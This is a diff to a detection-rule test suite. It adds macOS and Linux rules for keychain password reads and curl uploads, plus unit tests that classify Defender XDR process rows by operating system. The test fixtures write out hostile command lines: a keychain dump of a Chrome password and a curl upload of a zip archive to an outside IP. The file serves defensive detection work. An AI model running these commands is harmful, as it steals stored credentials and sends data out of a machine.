@@ -45,6 +45,10 @@ RULES = [
                "TargetFilename|endswith": "\\elevation_service.exe"}, "condition": "sel"}),
     r("Atomic MacOS Stealer - Persistence Indicators", "high", {"product": "macos", "category": "file_event"},
       {"sel": {"TargetFilename": "/Library/LaunchDaemons/com.finder.helper.plist"}, "condition": "sel"}),
+    r("Key From the Keychain", "high", {"product": "macos", "category": "process_creation"},
+      {"sel": {"CommandLine|contains": "find-generic-password"}, "condition": "sel"}),
+    r("Curl Upload", "medium", {"product": "linux", "category": "process_creation"},
+      {"sel": {"CommandLine|contains": "--data-binary @"}, "condition": "sel"}),
     r("Whoami Execution", "high", {**W, "category": "process_creation"},
       {"sel": {"Image|endswith": "\\whoami.exe"}, "condition": "sel"}),
 ]
@@ -90,6 +94,23 @@ class DefenderXdr(unittest.TestCase):
                "ProcessCommandLine": "whoami /all"}
         self.assertEqual(["Whoami Execution"], titles(row))
         self.assertEqual("C:\\Windows\\System32\\reg.exe", S.Event(row).get("ParentImage"))
+
+
+class DefenderOnAMac(unittest.TestCase):
+    """The rows name no system, and /usr/bin is also a folder of Linux"""
+    def row(self, name, line, by="/bin/zsh"):
+        return {"ActionType": "ProcessCreated", "FileName": name, "FolderPath": f"/usr/bin/{name}", "ProcessCommandLine": line,
+                "InitiatingProcessFileName": by.rsplit("/", 1)[1], "InitiatingProcessFolderPath": by}
+
+    def test_a_program_of_a_mac_or_its_folder_tells_the_system(self):
+        self.assertEqual(("process_creation", "macos"), cat(self.row("security", "security find-generic-password -wa Chrome")))
+        self.assertEqual(("process_creation", "macos"), cat(self.row("curl", "curl -o /Users/ann/Library/a https://example.org/a")))
+        self.assertEqual(("process_creation", "macos"), cat(self.row("curl", "curl https://example.org", by="/opt/homebrew/bin/bash")))
+        self.assertEqual(("process_creation", "linux"), cat(self.row("curl", "curl https://example.org/Users/ann/a", by="/usr/bin/bash")))
+
+    def test_the_rules_of_both_systems_run(self):
+        self.assertEqual(["Key From the Keychain"], titles(self.row("security", "security find-generic-password -wa Chrome")))
+        self.assertEqual(["Curl Upload"], titles(self.row("curl", "curl --data-binary @/private/tmp/o.zip http://203.0.113.9/up")))
 
 
 class CarbonBlack(unittest.TestCase):
